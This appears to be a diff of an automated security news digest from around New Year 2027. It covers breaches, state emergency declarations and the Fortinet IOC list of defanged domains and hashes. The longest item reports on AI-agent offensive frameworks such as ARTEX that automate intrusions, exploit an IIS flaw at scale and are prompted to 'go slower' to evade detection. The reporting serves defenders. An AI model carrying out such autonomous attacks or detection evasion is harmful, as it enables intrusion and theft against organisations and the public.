@@ -1,11 +1,83 @@
-# CI Overwatch digest: 2027-01-01 04:53 PHT
-412 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2027-01-01 09:58 PHT
+384 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (412)
+## Attacks, Breaches & Threat Intel (384)
 ### [(VIRTUAL EVENT) Know Your Attack Surface: Getting Ahead of Cyber Threats](https://www.darkreading.com/events/virtual-event-know-your-attack-surface-getting-ahead-of-cyber-threats)
 2027-02-09 · Dark Reading
 Evidence: press · single source · no text
+
+### [Intruder Breached Mistral AI’s Vibe Sandboxes, Exposure of Customer Code and Secrets Unresolved](https://databreaches.net/2026/12/31/intruder-breached-mistral-ais-vibe-sandboxes-exposure-of-customer-code-and-secrets-unresolved/)
+2026-12-31 · Databreaches.net · Bitdefender
+Evidence: press · 2 sources · excerpt only
+
+> ai recently confirmed what may have been its third security incident in 2026
+
+Mistral.ai recently confirmed what may have been its third security incident in 2026. Swati Khandelwal reports: An unidentified intruder accessed a limited number of Vibe sandboxes in early November, the French company Mistral AI told affected customers in an email last week. The sandboxes are temporary cloud workspaces where its Vibe assistant runs coding and...
+
+### [Virginia declares state of emergency over escalating AI cyberattacks](https://www.bleepingcomputer.com/news/security/virginia-declares-state-of-emergency-over-escalating-ai-cyberattacks/)
+2026-12-31 · Bleeping Computer
+Evidence: press · 3 sources · full text
+
+> These frameworks use AI agents to automate various stages of cyberattacks, including reconnaissance, vulnerability discovery, exploitation, privilege escalation, and data theft,...
+
+Virginia Governor Abigail Spanberger declared a state of emergency on Thursday in response to escalating cyber threats and ongoing cyberattacks targeting state agencies, fueled by artificial intelligence.
+
+The emergency declaration authorizes up to $12 million in emergency funding and activates the Virginia National Guard to support cybersecurity operations across the Commonwealth.
+
+"This declaration ensures Virginia can rapidly deploy resources, coordinate across all levels of government, and strengthen our defenses against bad actors and AI agents working to disrupt essential services," Spanberger said on X.
+
+According to the governor's executive order, Virginia has experienced multiple cyberattacks in recent weeks, including attacks targeting unemployment systems and a .NET-related attack targeting eight systems across four state agencies and an external vendor.
+
+Further cyberattacks between December 24 and December 25 impacted the Virginia Department of Social Services, including its CommonHelp and Virginia Case Management System applications.
+
+Another attack impacted Brandt Information Services, a third-party vendor that hosts the Virginia Department of Wildlife Resources' Go Outdoors Virginia website.
+
+The executive order warns that artificial intelligence is increasing the speed, scale, and effectiveness of cyberattacks to the point where the state's existing response capabilities are insufficient to address the threats.
+
+The 45-day emergency declaration allows state agencies to bypass normal procurement procedures to expedite acquiring cybersecurity services and technology, waive certain state regulations, and request emergency assistance from other states.
+
+The order also requires all state agencies to report cybersecurity incidents and threats to the Commonwealth's Cyber Center to coordinate a unified response.
+
+Virginia is at least the fifth U.S. state to declare a state of emergency this month in response to escalating AI-driven cyberattacks, with Maryland, Missouri, Kansas, and Wyoming issuing similar declarations earlier this month.
+
+The emergency declarations come amid a global surge in automated cyberattacks driven by the emergence of AI-powered penetration testing frameworks such as ARTEX and Cairn.
+
+These frameworks use AI agents to automate various stages of cyberattacks, including reconnaissance, vulnerability discovery, exploitation, privilege escalation, and data theft, with minimal human intervention.
+
+In November, the FBI warned that threat actors were weaponizing ARTEX in attacks worldwide, with some intrusions moving from initial targeting to privileged access in less than three hours.
+
+Earlier this month, the FBI urged organizations to automate their defenses to keep pace with the speed of these attacks.
+
+Last week, Cloudflare reported that its REACT Incident Response Unit had seen a staggering 3,000% increase in incident response calls since December 1, with multiple threat actors, including nation-state hackers, using agentic offensive frameworks to accelerate their attacks.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+AI-powered ARTEX attacks target US chipmakers, federal agencies
+
+Italy and Switzerland warn of autonomous AI-driven cyberattacks
+
+Wyoming declares state of emergency after flood of cyberattacks
+
+Mistral AI discloses breach, asks users to rotate credentials
+
+Orlando Health confirms disruption caused by AI-powered ARTEX cyberattack
+
+### [Update your Claude install to kill Anthropic’s data theft](https://databreaches.net/2026/12/31/update-your-claude-install-to-kill-anthropics-data-theft/)
+2026-12-31 · Databreaches.net · Anthropic
+Evidence: press · single source · excerpt only
+
+> William Gallagher reports: Claude for Mac and iPhone had code that collected and reported data about your device, your use patterns, and could even report how much you typed
+
+William Gallagher reports: Claude for Mac and iPhone had code that collected and reported data about your device, your use patterns, and could even report how much you typed. You should update now. … According to Anthropic software engineer Addy Osmani writing on X, the intention was to cut down on fraudulent sharing of Claude’s...
 
 ### [Apache Software Foundation data breach exposed backups and credentials](https://www.csoonline.com/article/4265857/apache-software-foundation-data-breach-exposed-backups-and-credentials.html)
 2026-12-31 · CSO Online
@@ -2195,14 +2267,6 @@ In a Form-8K filing with the U.S. Securities and Exchange Commission (SEC), the 
 
 Google's disclosure also came two days after French AI company Mistral said it suffered a security incident that impacted a limited number of Vibe sandboxes in early November 2026, urging customers to revoke and replace any credentials or secrets that may have been stored in the affected sandboxes.
 
-### [Phishers created fake video conference to fool CEO into giving up his password](https://www.theregister.com/security/2026/12/31/phishers-created-fake-video-conference-to-fool-ceo-into-giving-up-his-password/5318643)
-2026-12-31 · The Register Security
-Evidence: press · single source · full text
-
-> This week’s scary tale involves an elaborate phishing attempt that led someone to install malware
-
-Welcome back to PWNED, where we find new and exciting ways to suffer a security breach each week. This week’s scary tale involves an elaborate phishing attempt that led someone to install malware. Our tale of digital dysfunction comes courtesy of Shawn Munir, CEO of Yamammi Influencer Marketing. By his own admission, Munir is the victim here, but in his defense, this was one doozy of a phishing campaign. One day, Munir received an email from someone he considered an old mentor. The message read: “Hey Shawn, long time. Would love to hear what you've been up to.” As a result, Munir scheduled a call with the mentor on Microsoft Teams. When Munir logged into Teams, he saw his mentor and two other people moving around and talking to each other, but for some reason there was no sound. While he was on the call, he got a Telegram message telling him that he needed to download a software update to get the audio working. When he installed the software, it asked for the main password to his Mac, and he entered it. Little did he know that this was not the helpful update he needed. It did not fix the sound. And, after installing, he got another message on Telegram suggesting that they terminate the call and reschedule due to the audio issues. Later that evening, he got an email from his mentor saying, “I was hacked!” His security team immediately disconnected his Mac from Wi-Fi and changed all of his passwords, including both his main system password and 65 different credentials that were stored in his browser. So what happened? The thieves somehow got or created a video recording of his mentor talking and streamed that during the call, along with videos of two colleagues. Since they were all moving and talking, Munir assumed his sound was at fault, but he was never able to get sound to work even after installing their “update.” “I felt a bit stupid. But they made it really good. I could see my mentor's face on the call, so I didn't question it,” Munir told us. “What I learned is not to rush, because that's one of their tactics. Don't download or install anything while you're on a call without verifying it first. And don't save passwords in your browser anymore.” Fortunately, it looks like Munir didn’t suffer any data loss, but he believes that the thieves were after crypto and bank accounts. His team moved quickly to secure his accounts by rotating all his passwords. The message here is simple. Be very wary of any message that asks you to download and install an update. If Munir had gotten on the call but then refused to install the update he received over Telegram, he wouldn’t have been compromised. ®
-
 ### [Chicane: Open-source deception proxy for AI attackers](https://www.helpnetsecurity.com/2026/12/31/chicane-open-source-deception-proxy-ai-attackers/)
 2026-12-31 · Help Net Security
 Evidence: press · single source · full text
@@ -4337,66 +4401,6 @@ The incident comes amid wider interest in AI model code, with Google and others 
 
 News of the breach comes days after French company Mistral AI confirmed that a hacker accessed some Vibe sandboxes in November, possibly compromising customer code and uploaded files.
 
-### [Wyoming declares state of emergency after flood of cyberattacks](https://www.bleepingcomputer.com/news/security/wyoming-declares-state-of-emergency-after-flood-of-cyberattacks/)
-2026-12-29 · Bleeping Computer
-Evidence: press · 3 sources · full text
-
-> In a press conference yesterday, state officials confirmed that personal information of state employees and citizens was stolen in an attack on Christmas Day exploiting web...
-
-The State of Wyoming declared a state of emergency on Monday following multiple cyberattacks, the most recent of which affected government systems this month.
-
-In a press conference yesterday, state officials confirmed that personal information of state employees and citizens was stolen in an attack on Christmas Day exploiting web server and application flaws. A similar attack caused IT system outages on December 20.
-
-On December 8, software vendor CGI took systems offline after detecting suspicious activity at its data center, disrupting Wyoming’s financial systems.
-
-The next day, cybersecurity company CrowdStrike informed Wyoming’s Department of Enterprise Technology Systems (ETS) of a mass exploitation event affecting state servers.
-
-Wyoming Governor Mark Gordon's executive order authorizes the mobilization of the Wyoming National Guard and directs state agencies to coordinate with federal partners and pursue available recovery funding.
-
-It also mandates a comprehensive security assessment of the state's entire technology infrastructure to identify and remediate vulnerabilities.
-
-During the press conference, officials said that "earlier this month, a coordinated series of cyber incident, cyber incidences, and vendor linked disruptions impacted public sector infrastructure across more than 25 states."
-
-Governor Mark Gordon confirmed that "some personal information has been taken." ETS director Jeff Clines advised "members of the public to remain vigilant against potential phishing attempts and to monitor their accounts for unusual activity."
-
-According to the state’s ETS portal, the list of impacted services includes the Governor’s Office website, business registration and filing portals, healthcare applications, workforce services, and shared state login and identity services.
-
-Clines said that some agency applications and public facing portals were taken offline out of an abundance of caution. "Just because a website is offline does not indicate that it was compromised," the ETS director said.
-
-Despite the disruption and IT outages, statutory filing deadlines remain in effect, with alternative submission procedures made available.
-
-Impacted applications are being rebuilt on clean infrastructure, a process that takes time to complete, to ensure that attackers can no longer connect to the government systems.
-
-"Additionally, before returning online, each service must undergo a comprehensive security evaluation, vulnerability remediation, and credential reset," Clines explained.
-
-More than 30 state agencies, departments, boards, and services are listed as undergoing security evaluations or remediation.
-
-ETS states that it is coordinating its response with the Cybersecurity and Infrastructure Security Agency (CISA) and the Wyoming National Guard.
-
-According to Clines, some of the attacks targeting the state’s systems during the December 20 and 25 waves were assisted by AI tools, as shown by their sophistication and speed.
-
-Given that data theft was confirmed at yesterday’s press conference, Wyoming residents are advised to monitor their financial accounts, watch for phishing attempts, change reused passwords, and enable multi-factor authentication (MFA) where possible.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Czech government shuts down IT systems to contain cyberattack
-
-Japan suspends some online services after My Number Portal breach
-
-Financial services giant Voya discloses data breach affecting advisors
-
-Vodafone data breach exposes banking details of some UK customers
-
-USPS confirms cyberattack after 'The Cabal' claims data theft
-
 ### [Google Confirms Hackers Stole Gemini 4 AI Model Code in Christmas Cyberattack](https://thehackernews.com/2026/12/google-confirms-hackers-stole-gemini-4.html)
 2026-12-29 · The Hacker News
 Evidence: press · 2 sources · full text
@@ -4699,42 +4703,6 @@ For enterprises, the immediate priority is determining which credentials were st
 
 The broader lesson is that a vulnerability in a single infrastructure component can expose authentication information used across multiple services, leaving organizations with significant remediation work even after the original entry point has been closed.
 
-### [Portuguese Pop-Up Campaign Uses Browser Extensions to Steal Financial Data](https://feeds.fortinet.com/~/978196715/0/fortinet/blog/threat-research~Portuguese-PopUp-Campaign-Uses-Browser-Extensions-to-Steal-Financial-Data)
-2026-12-29 · Fortinet Threat Research · Fortinet
-Evidence: first-party · 2 sources · full text
-
-> FortiGuard IP Reputation and Anti-Botnet Security Service help block malware attacks by aggregating data on malicious source IPs from Fortinet’s distributed network of threat...
-
-Conclusion
-
-This campaign impersonates Microsoft software by using forged metadata, embedded comments, deceptive error messages, and common library names to reduce suspicion. It silently deploys a browser-based remote access module and a malicious extension to enable automated monitoring and remote control.
-
-The extension uses dynamic, server-supplied monitoring configurations to mirror legitimate site layouts and capture targeted data. Its dual-channel architecture supports C2 communication, monitoring, and data exfiltration over HTTP and WebSocket connections.
-
-Fortinet Protections
-
-The malware described in this report is detected and blocked by FortiGuard Antivirus as:
-
-JS/MalwThreat.BBB1!tr W64/Agent.ADP!tr W64/Agent.ADU!tr
-
-FortiGate, FortiMail, FortiClient, and FortiEDR support the FortiGuard Antivirus Service. Customers should keep the applicable protections up to date to help detect and block the malware described in this report.
-
-Organizations can also use the free Fortinet Certified Fundamentals (FCF) cybersecurity training to help employees understand today’s threat landscape and learn foundational cybersecurity concepts and technologies.
-
-FortiGuard IP Reputation and Anti-Botnet Security Service help block malware attacks by aggregating data on malicious source IPs from Fortinet’s distributed network of threat sensors, CERTs, MITRE, industry peers, and other global threat intelligence sources.
-
-Organizations affected by this or any other cybersecurity threat can contact the Global FortiGuard Incident Response Team.
-
-Indicators of Compromise (IOCs)
-
-Domains:
-
-usuario[.]mdfiscal[.]com intranet[.]bupcartorios[.]com rect[.]edgefiscal[.]com infra[.]grupoatpv[.]com fl[.]mvfiscal[.]com edata[.]psmassessoria[.]com intra[.]lpcontabil[.]com estoque[.]lojalumaia[.]store
-
-Files:
-
-00b0be8deed075f09f85b8e332a87f6a0198bef22f1befea8a2ed97330fe0481 8579c60643bcd73be3eaab3ae8413f013b234cdd5b641f7a03a0b406d78e8e96 74116835c2b69ba598f6008c968724950a5bb79e83293432ddc9176b2269f120 4715fa7403f4a51241e13b356ee014b22621bf734aed98a6d0412f664095ed9f 5ae40ee70bee501a46bcf0f5ed89f483e86caa9fe501182290360f44b0a0d2e1 151f1dc713682fe3c3f6afdee1b53443d3f09e47181a01be972a940e79369186
-
 ### [Portuguese Pop-Up Campaign Uses Browser Extensions to Steal Financial Data](https://feeds.fortinet.com/~/978196715/0/fortinet/blogs~Portuguese-PopUp-Campaign-Uses-Browser-Extensions-to-Steal-Financial-Data)
 2026-12-29 · Fortinet Blog · Fortinet
 Evidence: first-party · 2 sources · full text
@@ -4771,21 +4739,41 @@ Files:
 
 00b0be8deed075f09f85b8e332a87f6a0198bef22f1befea8a2ed97330fe0481 8579c60643bcd73be3eaab3ae8413f013b234cdd5b641f7a03a0b406d78e8e96 74116835c2b69ba598f6008c968724950a5bb79e83293432ddc9176b2269f120 4715fa7403f4a51241e13b356ee014b22621bf734aed98a6d0412f664095ed9f 5ae40ee70bee501a46bcf0f5ed89f483e86caa9fe501182290360f44b0a0d2e1 151f1dc713682fe3c3f6afdee1b53443d3f09e47181a01be972a940e79369186
 
-### [Wyoming Governor Gordon declares state of emergency in response to cyberattacks](https://databreaches.net/2026/12/29/wyoming-governor-gordon-declares-state-of-emergency-in-response-to-cyberattacks/)
-2026-12-29 · Databreaches.net
-Evidence: press · 3 sources · excerpt only
+### [Portuguese Pop-Up Campaign Uses Browser Extensions to Steal Financial Data](https://feeds.fortinet.com/~/978196715/0/fortinet/blog/threat-research~Portuguese-PopUp-Campaign-Uses-Browser-Extensions-to-Steal-Financial-Data)
+2026-12-29 · Fortinet Threat Research · Fortinet
+Evidence: first-party · 2 sources · full text
 
-> Mark Gordon held a press conference Monday to declare a state of emergency, following the most recent cyberattack, which forced many government websites, including that of the...
+> FortiGuard IP Reputation and Anti-Botnet Security Service help block malware attacks by aggregating data on malicious source IPs from Fortinet’s distributed network of threat...
 
-Laramie Boomerang reports: Gov. Mark Gordon held a press conference Monday to declare a state of emergency, following the most recent cyberattack, which forced many government websites, including that of the governor’s and secretary of state’s offices, to be taken down due to application vulnerabilities. “This executive order ensures Wyoming bring the full weight of...
+Conclusion
 
-### [HK: Matilda hospital hit by data breach, investigation under way](https://databreaches.net/2026/12/29/hk-matilda-hospital-hit-by-data-breach-investigation-under-way/)
-2026-12-29 · Databreaches.net
-Evidence: press · single source · excerpt only
+This campaign impersonates Microsoft software by using forged metadata, embedded comments, deceptive error messages, and common library names to reduce suspicion. It silently deploys a browser-based remote access module and a malicious extension to enable automated monitoring and remote control.
 
-> Wynna Wong reports: Hong Kong health authorities are investigating a data breach at Matilda International Hospital involving a system maintained by a third-party service...
+The extension uses dynamic, server-supplied monitoring configurations to mirror legitimate site layouts and capture targeted data. Its dual-channel architecture supports C2 communication, monitoring, and data exfiltration over HTTP and WebSocket connections.
 
-Wynna Wong reports: Hong Kong health authorities are investigating a data breach at Matilda International Hospital involving a system maintained by a third-party service provider as patients’ personal details and information about their spouses may have been compromised. The Department of Health said on Tuesday that it received a report from the private hospital the...
+Fortinet Protections
+
+The malware described in this report is detected and blocked by FortiGuard Antivirus as:
+
+JS/MalwThreat.BBB1!tr W64/Agent.ADP!tr W64/Agent.ADU!tr
+
+FortiGate, FortiMail, FortiClient, and FortiEDR support the FortiGuard Antivirus Service. Customers should keep the applicable protections up to date to help detect and block the malware described in this report.
+
+Organizations can also use the free Fortinet Certified Fundamentals (FCF) cybersecurity training to help employees understand today’s threat landscape and learn foundational cybersecurity concepts and technologies.
+
+FortiGuard IP Reputation and Anti-Botnet Security Service help block malware attacks by aggregating data on malicious source IPs from Fortinet’s distributed network of threat sensors, CERTs, MITRE, industry peers, and other global threat intelligence sources.
+
+Organizations affected by this or any other cybersecurity threat can contact the Global FortiGuard Incident Response Team.
+
+Indicators of Compromise (IOCs)
+
+Domains:
+
+usuario[.]mdfiscal[.]com intranet[.]bupcartorios[.]com rect[.]edgefiscal[.]com infra[.]grupoatpv[.]com fl[.]mvfiscal[.]com edata[.]psmassessoria[.]com intra[.]lpcontabil[.]com estoque[.]lojalumaia[.]store
+
+Files:
+
+00b0be8deed075f09f85b8e332a87f6a0198bef22f1befea8a2ed97330fe0481 8579c60643bcd73be3eaab3ae8413f013b234cdd5b641f7a03a0b406d78e8e96 74116835c2b69ba598f6008c968724950a5bb79e83293432ddc9176b2269f120 4715fa7403f4a51241e13b356ee014b22621bf734aed98a6d0412f664095ed9f 5ae40ee70bee501a46bcf0f5ed89f483e86caa9fe501182290360f44b0a0d2e1 151f1dc713682fe3c3f6afdee1b53443d3f09e47181a01be972a940e79369186
 
 ### [A Defensive Framework to Mitigate Agentic Attacks](https://thehackernews.com/2026/12/a-defensive-framework-to-mitigate.html)
 2026-12-29 · The Hacker News
@@ -8127,14 +8115,6 @@ The post 28th December– Threat Intelligence Report appeared first on Check Poi
 2026-12-28 · Dark Reading
 Evidence: press · single source · no text
 
-### [Hollywood-style cyberattacks became a reality in 2026, thanks to AI](https://www.theregister.com/security/2026/12/28/hollywood-style-cyberattacks-became-a-reality-in-2026-thanks-to-ai/5318335)
-2026-12-28 · The Register Security
-Evidence: press · single source · full text
-
-> “With ARTEX, which made this open source agentic offensive security framework available, it's no surprise that bad actors have picked it up to launch automated attacks at...
-
-Launched in July 2026, ARTEX has only recently come onto the radar. As of December 2026, the offensive framework and cousins like CAIRN, CyberStrikeAI, HexStrike AI, and PentAGI have struck fear into the hearts of defenders everywhere with their ability to find and exploit vulns with minimal human involvement. This month alone, we saw digital intruders use ARTEX and other tools to run lightning-fast, automated attack chains against thousands of internet-facing Microsoft IIS servers, planting web shells on more than 80 US government servers, stealing credentials and other secrets from enterprises, and deploying ransomware and other malware across the globe. “We're in a period of SI-enabled attacks right now, with minimal human involvement, and ARTEX certainly being the most popular,” Michael Machtinger, deputy assistant director in the FBI's Cyber Division, told The Register. The FBI and the rest of the US federal government have been directed by President Trump to call the tech “super intelligence” and “SI” instead of artificial intelligence and AI. “We had been in a transition space where, a couple years ago, we saw malicious cyber actors, be they nation-state or criminal actors, using SI in the way that the rest of the population uses it: to help them write things, to help research things,” Machtinger said. Then, in September 2025, law enforcement and the rest of the world got a “preview of what was to come,” he added. This is when Anthropic detected a Chinese state-sponsored cyber-espionage campaign targeting about 30 high-profile companies and government organizations. The cyberspies used its Claude Code AI tool to automate 80 to 90 percent of tactical operations in the attacks, a handful of which succeeded. Since then, attackers’ use of AI to automate every step in their digital break-ins has moved into hyperdrive. By the end of 2026, “we’re at the end of that transition period,” Machtinger told us. “It’s certainly been a shift in tactics that we've had to wrap our arms around, the same way that the rest of the industry has.” This means additional challenges for both security teams defending their organizations from and responding to ARTEX-enabled attacks, and law enforcement hunting the criminals who are operating the AI tools. “For defenders: it's a matter of speed and the broadness of the attacks. Sometimes these attacks can seem like multiple attacks at the same time, when it's actually that the framework orchestration agents are taking different pathways to try to get into the systems,” Machtinger said. “From a law enforcement perspective, attribution is a challenge because these attacks are launched from residential proxies or other infrastructure that's difficult for us to trace back to the specific actor who's conducting it.” This should not come as a surprise to anyone, according to Vasu Jakkal, the chief strategy and business officer at Armadin, which is Kevin Mandia’s security startup that uses swarms of autonomous AI agents to simulate real-world cyberattacks. “We knew that attackers were already using AI hacking tools,” Jakkal told The Register. “With ARTEX, which made this open source agentic offensive security framework available, it's no surprise that bad actors have picked it up to launch automated attacks at scale,” Jakkal continued. “There have been so many watershed moments, just even in the last 45 days, with the ability of attackers now to lower the barriers of attack, and going from finding a vulnerability to exploiting it - really collapsing that time. Agentic AI is enabling them to change that asymmetry of the threat landscape and the cyber attacks.” It has been quite the year. ARTEX’s year in review In July, a developer named Autumn-27 published an open source, autonomous penetration testing platform called ARTEX on GitHub. In early October, Autumn-27 pulled the GitHub repo after reports of multiple attackers abusing the agentic tool to compromise tens of thousands of individuals and organizations. By then, however, the genie was out of the bottle. Attackers continue to use copied forks, archived versions, and a commercial edition called ARTEX PRO. “Adversaries are typically lazy, and even though AI has made it easier for them to build their own coding tools, they were effectively waiting for someone to package it up,” Brandon Dixon, CTO and co-founder of Ent, a security startup that protects endpoints from human and agentic threats, told The Register. “ARTEX did a great job of that.” ARTEX works with almost any LLM, allowing the user to select whatever model they want, and it uses multiple AI agents for different tasks, automating the entire intrusion from recon to data theft. The operator, using natural language, sets goals and targets, and then agents break the attack into separate tasks and execute them, running tools and creating scripts, even developing new plans to achieve the objective if one path is blocked. “We first became aware of ARTEX being used as an offensive cyber tool around the end of the summer, beginning of the fall, during a series of reported attacks that were pretty high-profile in nature,” Machtinger remembered. In late September and early October, financially motivated criminals used ARTEX to break into internet-facing systems at at least five major South Korean banks and stole personal data belonging to about 67,000 people. Later in October, a China-linked group used ARTEX to automate attacks against more than 2,250 downstream Microsoft tenants following a breach involving ConnectWise Cloud Backup, gaining privileged cloud access at a number of organizations. Amazon CISO CJ Moses said suspected Chinese spies used Cairn, another open source pentesting framework, to autonomously find a zero-day bug and break into university networks, carrying out multi-stage intrusions with no human assistance over a 48-hour period in September. Around the same time, Gambit Security's threat intelligence team documented a Chinese-speaking operator using Cairn and other AI tools to carry out at least 105 attacks, managing to compromise, "to varying degrees," at least 27 companies. “Also, in October, we saw a healthcare services institution that was targeted and attacked, which resulted in millions of payment card numbers being exfiltrated,” Machtinger said. Between October 3 and November 5, Amazon’s MadPot honeypot threat sensors detected two ARTEX campaigns: one that allowed thieves to steal AI credentials at “industrial scale” to gain free access to models, and a second that generated deepfake videos to trick live selfie checks. In the first one, miscreants used AI agents to steal API keys and then feed these keys into the ARTEX framework’s model gateway to power more agents searching for more AI model access keys. In a second campaign, attackers used multiple agents to create real-time deepfake videos and forge ID photos in an attempt to bypass identity verification checks at two cryptocurrency exchanges, drain account balances, and cash out stolen coins. While the end goal was stealing cryptocurrency, the campaign illustrates how ARTEX runs several sessions simultaneously, with multiple agents working toward the same result. “Earlier this year, each of those steps would have been a different agent or at least a human orchestrating behind the scenes,” Moses told The Register. “This is all happening multi-step, putting all of these things together in a manner that a human need not be involved except for awaiting the outcome. This is where we started to realize: This is the new situation that we're in. And we're going to have to make sure that we are working to those same timelines.” In other words: defense at machine speed. The FBI also sounded the alarm the same day as Amazon’s ARTEX alert, noting, “ARTEX significantly reduces the time required to chain attack techniques, with some intrusions progressing from initial targeting to privileged access in under three hours.” The federal cops said they’ve tracked a variety of attackers using ARTEX since August, targeting organizations globally across multiple sectors - financial services, government, technology, defense, semiconductor, energy, healthcare, manufacturing, telecommunications, and legal industries. “The important thing to note is this tradecraft is not limited to any specific actor,” Machtinger told us. “What we've seen, and certainly what industry has reported: cyber criminals, nation-state actors, anyone conducting malicious cyber activity now, has these tools available that allow them to operate much faster and much more broadly than they could have as humans.” The Q4 from hell Google, in its fourth-quarter 2026 AI threat tracker, documented a suspected Russian-speaking operator using a multi-agent framework called exploit_agent that integrated with multiple frontier and local models to turn security patches into working exploits with no human in the loop. “That was the first time that we saw an adversary being taken out of the loop,” Kimberly Goody, who leads the Cyber Threat Coordination Center for Google Threat Intelligence Group, said in an interview. “In this case, to identify vulnerabilities and also draft the actual exploit that allowed them to compromise organizations.” The report also documents other instances of attackers moving beyond manual LLM prompting during cyberattacks and instead deploying autonomous, multi-agent offensive security frameworks including CAIRN, CyberStrikeAI, HexStrike AI, and PentAGI to carry out multi-stage intrusions. These include both financially motivated cybercriminals and cyber-espionage groups. “This last quarter has been very, very busy,” Goody said. “When we look back to the beginning of the year, AI was more of this passive advisor, and now we're seeing threat actors plug it directly into live intrusions and it makes decisions on its own.” A couple of agentic trends stand out, she told The Register. “We’re seeing adoption of these multi-agent frameworks, en masse, with the same open source frameworks popping up across unrelated intrusions by unrelated actors, and seeing the speed of those attacks layered onto that rate,” Goody said. “We see threat actors successfully go from compromising an initial account to achieving more deep system access in a couple of hours, or in some cases just 15 minutes.” Additionally, “now we are seeing adversaries taking the human out of the loop in a lot of these interactions,” Goody continued, adding, “there is always still like a human defining the objective.” By December, this extra speed boost from agentic frameworks was on full display. “It’s moving so fast,” Halcyon Ransomware Research Center SVP Cynthia Kaiser told The Register. Asked which attack best illustrated the speed and scale at which agentic frameworks allow digital intruders to operate, Kaiser didn't hesitate: “NemesIIS.” “It really gave me that aha moment of this isn't a person who's deciding on an operation and then pushing those agents toward a target,” Kaiser said. “This seems like a team of agents who have been given instructions to do things, and are taking actions consistent with those instructions. But they don't need a human to come in and say, ‘Operationalize this.’” All roads lead to NemesIIS NemesIIS (CVE-2026-142748) is a critical, unauthenticated remote code execution vulnerability that affects Microsoft's IIS and .NET Framework. Redmond disclosed the code-injection bug during December’s massive Patch Tuesday CVE dump, initially labeling it as “exploitation more likely.” Perhaps unsurprisingly, AI helped find the flaw. Searchlight Cyber researcher Adam Kues used OpenAI’s Daybreak models and Codex to assist in discovering NemesIIS, and both Searchlight Cyber and OpenAI jointly reported the vulnerability to Microsoft on December 2. Soon after Microsoft published its Patch Tuesday fix, VulnCheck released a root-cause analysis with a basic proof-of-concept exploit, and Searchlight Cyber published a full technical write-up a day later. Also on Wednesday, both the US and UK governments warned that NemesIIS was under attack. “The scope of NemesIIS is massive,” ThreatLocker CEO Danny Jenkins told The Register in an earlier interview during which he described the CVE as “one of the most dangerous vulnerabilities I’ve seen in my career.” “I was on the phone with the FBI on Wednesday and they said three million businesses are currently vulnerable,” he told us. “We saw exploit attempts within three minutes of the announcement, and have seen at least 100 attempted cases. I expect we will see those for some time.” British cybersecurity company Infrawatch, which has also been tracking the NemesIIS attacks, said a Chinese-speaking intruder used ARTEX to compromise at least 80 internet-facing US government websites in under 13 hours. These reportedly included seven federal agencies, including three with national security responsibilities; three US federal courts; 10 state agencies; and 45 municipal government bodies. Hudson Rock CTO Alon Gal told The Register that targeted US agencies included NASA, the US Department of Energy, the US Patent and Trademark Office, the National Park Service, national laboratories, and national security facilities. Soon after, ransomware crews joined in, abusing the flaw to infect systems with data-locking malware. Other criminals exploiting NemesIIS used a self-spreading worm to automate victim discovery and infection. Every security researcher that The Register has spoken with about NemesIIS - and even Microsoft, in its own blog - has said they observed attackers using ARTEX and other agentic frameworks to exploit the critical security flaw. While we still don’t know the full extent of these attacks, and probably won’t for quite some time, Huntress reports at least 3,722 servers in about 3,354 organizations were compromised as of December 15. “Take NemesIIS, and the reporting of about 80 federal agencies targeted within a matter of hours,” Kaiser told us. “That tells me there’s no longer a human seeing there's a vulnerability and then using AI to develop an exploit. That has to be a team of AI agents that are scraping the internet, seeing when those vulnerabilities are announced and getting to work” reverse engineering the patch. “When I was dealing with a [Chinese]-speaking campaign back in 2021, 2022 against the same types of targets, it was slow - months, if not years,” Kaiser, former deputy assistant director of the FBI’s Cyber Division, said. “With ARTEX, they can move so much faster than we can patch and keep up.” Bring on the noise If there’s any silver lining in the ARTEX cloud, it’s that the malicious activities orchestrated by these agentic frameworks are noisy, and thus easier to detect. “It would be worse if it was stealthy,” Kaiser said. In one intrusion documented by Huntress, an ARTEX agent executed 273 commands in under an hour, including a burst of 82 commands inside a single 10-minute window. Microsoft, in disclosing the ConnectWise supply chain attack, said the attackers used ARTEX to blast 2,900 failed sign-in attempts per minute against 327 accounts from a single IP address. Google, in an October ARTEX and Friends report, documented an ARTEX intrusion during which its threat hunters observed 27 events in 23 seconds, while agents rapidly probed AWS permissions across different security groups. “While preparing potential exfiltration scripts, ARTEX was capable of successfully adapting to errors quoting ‘script too large’ by trimming the script and relaunching it to successfully deploy a 17-snapshot instance in approximately 10 seconds,” the report said. Despite the noisiness now, all of the security experts we spoke to for this story expect this to change in the near future. “As we head into 2027, as we shift into a different defensive posture across the industry, detection [of agentic frameworks] is not difficult,” Machtinger said. But, he added, “we certainly are seeing advancements made” to make ARTEX and its peers less noisy, “and gaps in the abilities of the tools will be closed in a matter of time.” Attackers are also paying attention to defenders’ warnings that the noisy attacks make detection easier, according to Dixon, who told us about one custom build that told the AI agents to “go slower.” “Two words in a prompt,” he said. “It’s not measured in days, weeks, or months. It’s measured in seconds. You don’t even need a human in the loop to update the prompt. If I were an adversary, I would have something monitoring all of the defenders right now, such that any time they put anything out, I have an agentic loop that is automatically putting counter detections in place to get past their detections.” AI shifted the threat landscape At the end of November, the FBI launched a new cyber-defense initiative called Countershift to help organizations defend against automated, AI-enabled cyberattacks by taking six actions: defend at machine speed, secure machine identities, secure the software you trust, secure and harness artificial intelligence, verify who gets access, and be able to operate through disruption. “Especially in critical infrastructure, there's got to be an ability to operate through disruption,” Machtinger said. “How do you keep key elements of the services that you provide going in the midst of a cyber attack?” Plus, Countershift campaign or not, the 